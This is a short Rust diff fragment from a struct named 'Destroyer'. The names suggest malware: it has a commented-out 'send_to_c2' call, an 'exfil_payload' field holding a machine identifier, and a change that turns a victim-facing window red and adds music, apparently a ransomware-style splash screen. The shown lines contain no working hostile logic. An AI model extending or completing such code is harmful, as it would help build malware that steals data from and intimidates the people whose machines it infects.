@@ -88,11 +88,7 @@ impl Destroyer {
 
 
         // self.send_to_c2();
-        let gui = gui::window::GUI_window::new(
-            self.exfil_payload.machine_identifier.clone(),
-            Color32::from_rgb(255, 182, 193)
-        );
-        gui.build_gui();
+        gui::window::GUI_window::new(self.exfil_payload.machine_identifier.clone(),Color32::from_rgb(255, 0, 0)).play_music().build_gui();
 
     }
 
